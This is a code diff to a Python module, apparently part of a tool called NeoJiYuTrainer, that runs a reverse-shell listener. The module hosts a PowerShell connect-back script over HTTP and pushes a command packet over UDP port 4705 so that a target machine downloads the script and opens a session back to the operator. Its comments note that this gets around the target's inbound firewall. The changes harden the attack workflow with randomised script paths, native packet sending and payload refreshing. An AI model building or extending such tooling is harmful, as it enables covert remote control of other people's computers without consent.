@@ -5,8 +5,10 @@
 目标连回来的是它自己发起的出站连接，因此不受目标入站防火墙限制。
 """
 
+import secrets
 import socket
 import threading
+from collections import deque
 from contextlib import suppress
 
 from NeoJiYuTrainer.Packets import Codec as protocol
@@ -111,11 +113,14 @@ class ShellServer:
         self._thread = None
         self._reader = None
         self._lock = threading.Lock()
-        self._output = []
+        self._output = deque(maxlen=4096)
         self._address = ""
         self._port = int(port)
         self._http_port = 0
         self._closed = False
+        # 每次监听用随机路径，避免局域网内任意主机猜到 /s.ps1 后抢在目标
+        # 之前取走脚本或用它抢占 TCP 会话。
+        self._script_path = "/s/%s.ps1" % secrets.token_urlsafe(8)
 
     @property
     def port(self):
@@ -201,7 +206,11 @@ class ShellServer:
         """
         if not self._http_port:
             raise ValueError("请先开始监听，再生成连接命令")
-        text = connect_command(self.callback_host(), self._http_port)
+        # 目标地址可能在“开始监听”之后才改；原生脚本服务保存的是启动时的
+        # 正文，生成命令前用最新 target 刷新一次，避免目标连回旧网卡地址。
+        if self._http is not None and hasattr(self._http, "set_body"):
+            self._http.set_body(self.script())
+        text = connect_command(self.callback_host(), self._http_port, self._script_path)
         if len(text) > MAX_COMMAND_CHARS:
             raise ValueError(
                 "连接命令超过远程命令通道容量（%d 个字符）" % MAX_COMMAND_CHARS
@@ -255,10 +264,14 @@ class ShellServer:
         if self._http is not None:
             self._http.close()
             self._http = None
+        self._http_port = 0
         self._push("\n监听已停止\n")
 
     def _serve_script(self, request):
-        """把当前反弹脚本发给目标，任何路径都返回同一份脚本。"""
+        """把当前反弹脚本发给目标，只接受本次监听的随机路径。"""
+        if request.path.split("?", 1)[0] != self._script_path:
+            request.send_error(404)
+            return
         body = self.script().encode("utf-8")
         request.send_response(200)
         request.send_header("Content-Type", "text/plain; charset=utf-8")
@@ -267,7 +280,16 @@ class ShellServer:
         request.wfile.write(body)
 
     def _start_http(self):
-        """启动只提供脚本的小型 HTTP 服务。"""
+        """启动只提供脚本的小型 HTTP 服务，优先用原生实现。"""
+        from NeoJiYuTrainer.System.Net import Native as native
+
+        native_server = native.script_server_start(
+            self.bind_ip, self.script(), self._script_path
+        )
+        if native_server is not None:
+            self._http = native_server
+            self._http_port = native_server.port
+            return
         http = HostedHttpServer(bind_host=self.bind_ip, handler=self._serve_script)
         self._http = http
         self._http_port = http.port
@@ -398,11 +420,12 @@ def send_command(host, command, port=4705, report=None):
         "下发连接命令",
         "目标：%s；端口：%d；报文：%d 字节" % (host, port, len(packet)),
     )
-    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-    try:
-        sent = sock.sendto(packet, (host, port))
-    finally:
-        sock.close()
+    from NeoJiYuTrainer.System.Net import Native as native
+
+    sent_count = native.send([packet], [host], port)
+    if sent_count <= 0:
+        raise OSError("连接命令未能发出，目标地址不可达")
+    sent = len(packet)
     if report:
         report("远程命令 → %s（%d 字节）" % (host, sent))
     return sent
